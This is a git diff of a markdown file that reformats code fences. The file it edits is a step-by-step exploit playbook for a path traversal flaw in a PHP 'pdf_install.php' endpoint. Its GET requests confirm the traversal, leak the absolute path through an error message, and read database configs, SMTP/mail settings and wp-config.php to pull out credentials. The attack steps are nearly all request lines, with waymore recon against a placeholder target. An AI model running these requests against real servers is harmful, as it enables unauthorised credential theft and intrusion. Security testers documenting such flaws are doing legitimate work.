@@ -22,7 +22,7 @@ sanitization → arbitrary file read. Two-step escalation:
 
 ### Step 1 — Confirm traversal primitive
 
-```
+```http
 GET /program/pdf/pdf_install.php?filename=index.php
 ```
 
@@ -31,7 +31,7 @@ sanitization.
 
 ### Step 2 — Trigger error to disclose absolute path
 
-```
+```http
 GET /program/pdf/pdf_install.php?filename=nonexistent_xyzabc.txt
 # Warning: readfile(/home/hosting_users/<account>/www/program/pdf/nonexistent_xyzabc.txt): failed to open stream
 ```
@@ -40,7 +40,7 @@ Count components → traversal depth.
 
 ### Step 3 — Verify depth
 
-```
+```http
 GET /program/pdf/pdf_install.php?filename=../../index.php
 # Expected: 57–200 KB file download — confirms two-level traversal reaches document root
 ```
@@ -53,7 +53,7 @@ waymore -i target.example.com -mode U -oU urls.txt && grep -E '/(mysql|config|db
 
 ### Step 5 — Read database config
 
-```
+```http
 GET /program/pdf/pdf_install.php?filename=../../mysql/db_config.php
 ```
 
@@ -66,7 +66,7 @@ $DBCONF[passwd] = "<db_password>";
 
 ### Step 6 — Enumerate additional credential files
 
-```
+```http
 GET /program/pdf/pdf_install.php?filename=../../config/smtp.php
 GET /program/pdf/pdf_install.php?filename=../../config/mail.php
 GET /program/pdf/pdf_install.php?filename=../../../wp-config.php
